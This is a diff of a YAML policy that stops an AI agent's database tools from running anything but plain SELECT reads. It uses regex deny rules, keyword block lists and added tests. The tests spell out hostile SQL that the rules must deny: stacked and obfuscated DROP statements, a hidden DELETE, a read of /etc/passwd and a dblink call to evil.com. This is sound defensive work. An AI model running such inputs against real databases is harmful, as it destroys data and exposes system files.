@@ -1,15 +1,10 @@
-schema_version: 1
+schema_version: 2
 policy_id: pol-db-protect
 name: db-protect
 description: >
-  Pre-execution gate for the database tool. Splits rules cleanly by
-  category so an auditor can see which class each violation belongs to:
-    - DDL  : schema-level destructive ops (DROP, TRUNCATE, ALTER)
-    - DML  : row-level writes               (DELETE, UPDATE, INSERT)
-    - DCL  : access-control verbs           (GRANT, REVOKE)
-  Read tools (list_tables, describe_table, SELECT-only query) are
-  allowed. Every other path goes through the right deny rule and gets
-  its own citation in the audit chain.
+  Pre-execution gate for the Postgres demo tools. Blocks destructive DDL/DML
+  tools by name and permits only plain SELECT reads with allowlisted functions
+  on the query tool.
 version: 1
 status: approved
 mode: enforcement
@@ -25,10 +20,26 @@ scope:
   tool_groups:
     - database_ops
 
+lists:
+  reads: [select, with]
+  destroy: [drop, truncate]
+  changes: [insert, update, delete, merge, into, create, alter, drop, grant, revoke, call,
+    execute, prepare, lock, set, copy, do, listen, notify, refresh, reindex, cluster, vacuum,
+    security, import, share]
+  syntax: [in, and, or, not, 'on', from, join, where, having, when, then, else, case, by, as,
+    over, exists, any, all, some, union, select, distinct, like, between, interval, partition,
+    values, using, except, intersect, filter, within, group]
+  functions: [count, sum, avg, min, max, now, current_timestamp, current_date, lower, upper,
+    length, coalesce, nullif, abs, round, cast, to_char, to_date, to_number, extract]
+
+patterns:
+  before_word: '^|[^a-z_]'
+  call_name: '${syntax}|${functions}'
+  hidden: '[\x00-\x08\x0b\x0c\x0e-\x1f\x7f\x{85}\x{A0}\x{1680}\x{2000}-\x{200F}\x{2028}-\x{202F}\x{205F}-\x{2064}\x{3000}\x{FEFF}\x{17F}\x{212A}]'
+
 rules:
-  # ── Tool-level blunt denies (DDL/DML by tool name) ──────────────────
   - rule_id: rule-ddl-block-drop
-    name: DDL — block drop_table tool
+    name: DDL - block drop_table tool
     rule_type: threshold
     conditions:
       field: tool_name
@@ -44,12 +55,11 @@ rules:
       document_id: doc-db-runbook
       section: "1.1"
       excerpt: >
-        DDL — Destructive schema changes (DROP, TRUNCATE, ALTER) require
-        an approved change ticket and are never executed by automated
-        agents.
+        Destructive schema changes (DROP, TRUNCATE, ALTER) require an
+        approved change ticket and are never executed by automated agents.
 
   - rule_id: rule-ddl-block-truncate
-    name: DDL — block truncate_table tool
+    name: DDL - block truncate_table tool
     rule_type: threshold
     conditions:
       field: tool_name
@@ -65,7 +75,7 @@ rules:
       excerpt: TRUNCATE is a DDL destructive operation and is denied.
 
   - rule_id: rule-dml-block-delete-tool
-    name: DML — block delete_rows tool
+    name: DML - block delete_rows tool
     rule_type: threshold
     conditions:
       field: tool_name
@@ -81,62 +91,135 @@ rules:
       document_id: doc-db-runbook
       section: "1.2"
       excerpt: >
-        DML — Row deletion is logged-only; row mutations (DELETE,
-        UPDATE, INSERT) require human approval.
+        Row mutations (DELETE, UPDATE, INSERT) require human approval.
 
-  # ── Semantic gate on the `query` tool's SQL (replaces 3 regex rules) ─
   - rule_id: rule-query-must-be-clean-select
-    name: query — only a pure SELECT, no dynamic SQL, no program exec
-    rule_type: sql_classify
+    name: query - only a pure SELECT with allowlisted functions
+    rule_type: regex
     conditions:
       and:
-        # Only fire for the read tool. tool_name + tool_group are scope
-        # but the engine still evaluates rules for every matched policy;
-        # the AND keeps the parser cost off other tools.
         - field: tool_name
           operator: eq
           value: query
-        - sql_classify:
-            field: parameters.sql
-            dialect: postgres
-            require:
-              top_level_kinds: [SELECT]
-              no_dynamic_sql: true
-              no_program_exec: true
-              allowed_functions:
-                - count
-                - sum
-                - avg
-                - min
-                - max
-                - now
-                - current_timestamp
-                - current_date
-                - lower
-                - upper
-                - length
-                - coalesce
-                - nullif
-                - abs
-                - round
-                - cast
-                - to_char
-                - to_date
-                - to_number
-                - extract
+        - or:
+            - field: parameters.sql
+              operator: regex
+              value: '(?i)${before_word}${destroy}(?:[^a-z0-9_(]|$)'
+            - not:
+                field: parameters.sql
+                operator: regex
+                value: '(?i)^[\s(]*${reads}\b'
+            - field: parameters.sql
+              operator: regex
+              value: ';\s*\S'
+            - field: parameters.sql
+              operator: regex
+              value: '--|/\*|[\\$]|${hidden}'
+            - field: parameters.sql
+              operator: regex
+              value: '(?i)${before_word}${changes}(?:[^a-z0-9_]|$)'
+            - not:
+                field: parameters.sql
+                operator: regex
+                value: '(?i)^(?:[^(]|\b(?:${call_name})\s*\((?:\s*\()*|[,=<>!+*/%|-]\s*\((?:\s*\()*)*$'
+            - field: parameters.sql
+              operator: regex
+              value: '[.$@\x{80}-\x{10FFFF}]\s*(?i:${call_name})\s*\('
     effect: deny
     effect_config:
       severity: critical
       suggested_response: >
-        The query tool accepts read-only SELECT statements only. The
-        SQL you sent is not a single top-level SELECT, calls a function
-        outside the allowlist, uses dynamic SQL (DO/EXECUTE/CALL), or
-        reaches the shell via COPY ... FROM/TO PROGRAM.
+        The query tool accepts read-only SELECT statements only. Only single
+        SELECT queries using allowlisted functions are permitted.
     citation:
       document_id: doc-db-runbook
       section: "1.3"
       excerpt: >
-        Defense in depth — the agent's query path is parsed by the
-        proxy's SQL classifier. Only a single top-level SELECT is
-        accepted; every other statement shape is denied regardless of
-        whether the destructive verb appears literally in the input.
+        Only a single read-only SELECT using allowlisted functions is accepted
+        on the query tool; every other statement shape is denied.
+
+tests:
+  - call: {tool_name: list_tables, tool_group: database_ops, parameters: {}}
+    expect: allow
+  - call: {tool_name: describe_table, tool_group: database_ops, parameters: {table: users}}
+    expect: allow
+  - call: {tool_name: query, tool_group: database_ops, parameters: {sql: "SELECT id FROM users"}}
+    expect: allow
+  - call: {tool_name: query, tool_group: database_ops, parameters: {sql: "SELECT count(*), sum(amount) FROM payments"}}
+    expect: allow
+  - call: {tool_name: query, tool_group: database_ops, parameters: {sql: "SELECT lower(email) FROM users WHERE id IN (1, 2)"}}
+    expect: allow
+  - call: {tool_name: query, tool_group: database_ops, parameters: {sql: "WITH recent AS (SELECT id FROM users) SELECT count(*) FROM recent"}}
+    expect: allow
+  - call: {tool_name: drop_table, tool_group: database_ops, parameters: {table: users}}
+    expect: deny
+    rule: rule-ddl-block-drop
+  - call: {tool_name: truncate_table, tool_group: database_ops, parameters: {table: users}}
+    expect: deny
+    rule: rule-ddl-block-truncate
+  - call: {tool_name: delete_rows, tool_group: database_ops, parameters: {table: users, where: "id=1"}}
+    expect: deny
+    rule: rule-dml-block-delete-tool
+  - call: {tool_name: query, tool_group: database_ops, parameters: {sql: "DROP TABLE users"}}
+    expect: deny
+    rule: rule-query-must-be-clean-select
+  - call: {tool_name: query, tool_group: database_ops, parameters: {sql: "DrOp TaBlE users"}}
+    expect: deny
+    rule: rule-query-must-be-clean-select
+  - call: {tool_name: query, tool_group: database_ops, parameters: {sql: "DROP/**/TABLE users"}}
+    expect: deny
+    rule: rule-query-must-be-clean-select
+  - call: {tool_name: query, tool_group: database_ops, parameters: {sql: "SELECT 1; DROP TABLE users"}}
+    expect: deny
+    rule: rule-query-must-be-clean-select
+  - call: {tool_name: query, tool_group: database_ops, parameters: {sql: "ALTER TABLE users ADD COLUMN x INT"}}
+    expect: deny
+    rule: rule-query-must-be-clean-select
+  - call: {tool_name: query, tool_group: database_ops, parameters: {sql: "CREATE TABLE foo (id INT)"}}
+    expect: deny
+    rule: rule-query-must-be-clean-select
+  - call: {tool_name: query, tool_group: database_ops, parameters: {sql: "DELETE FROM users"}}
+    expect: deny
+    rule: rule-query-must-be-clean-select
+  - call: {tool_name: query, tool_group: database_ops, parameters: {sql: "UPDATE users SET email = NULL"}}
+    expect: deny
+    rule: rule-query-must-be-clean-select
+  - call: {tool_name: query, tool_group: database_ops, parameters: {sql: "INSERT INTO users (email) VALUES ('a@b.c')"}}
+    expect: deny
+    rule: rule-query-must-be-clean-select
+  - call: {tool_name: query, tool_group: database_ops, parameters: {sql: "GRANT ALL ON users TO public"}}
+    expect: deny
+    rule: rule-query-must-be-clean-select
+  - call: {tool_name: query, tool_group: database_ops, parameters: {sql: "REVOKE INSERT ON users FROM bob"}}
+    expect: deny
+    rule: rule-query-must-be-clean-select
+  - call: {tool_name: query, tool_group: database_ops, parameters: {sql: "DO $$ BEGIN EXECUTE 'DR'||'OP TABLE users'; END $$;"}}
+    expect: deny
+    rule: rule-query-must-be-clean-select
+  - call: {tool_name: query, tool_group: database_ops, parameters: {sql: "PREPARE p AS DROP TABLE users"}}
+    expect: deny
+    rule: rule-query-must-be-clean-select
+  - call: {tool_name: query, tool_group: database_ops, parameters: {SQL: "DROP TABLE x"}}
+    expect: deny
+    rule: rule-query-must-be-clean-select
+  - call: {tool_name: query, tool_group: database_ops, parameters: {q: "DROP TABLE x"}}
+    expect: deny
+    rule: rule-query-must-be-clean-select
+  - call: {tool_name: query, tool_group: database_ops, parameters: {sql: "WITH d AS (DELETE FROM users RETURNING *) SELECT * FROM d"}}
+    expect: deny
+    rule: rule-query-must-be-clean-select
+  - call: {tool_name: query, tool_group: database_ops, parameters: {sql: "WITH u AS (UPDATE users SET email='evil' RETURNING id) SELECT * FROM u"}}
+    expect: deny
+    rule: rule-query-must-be-clean-select
+  - call: {tool_name: query, tool_group: database_ops, parameters: {sql: "EXPLAIN ANALYZE DELETE FROM users"}}
+    expect: deny
+    rule: rule-query-must-be-clean-select
+  - call: {tool_name: query, tool_group: database_ops, parameters: {sql: "SELECT pg_read_binary_file('/etc/passwd')"}}
+    expect: deny
+    rule: rule-query-must-be-clean-select
+  - call: {tool_name: query, tool_group: database_ops, parameters: {sql: "SELECT pg_reload_conf()"}}
+    expect: deny
+    rule: rule-query-must-be-clean-select
+  - call: {tool_name: query, tool_group: database_ops, parameters: {sql: "SELECT * FROM dblink('host=evil.com','SELECT 1') AS t(c int)"}}
+    expect: deny
+    rule: rule-query-must-be-clean-select
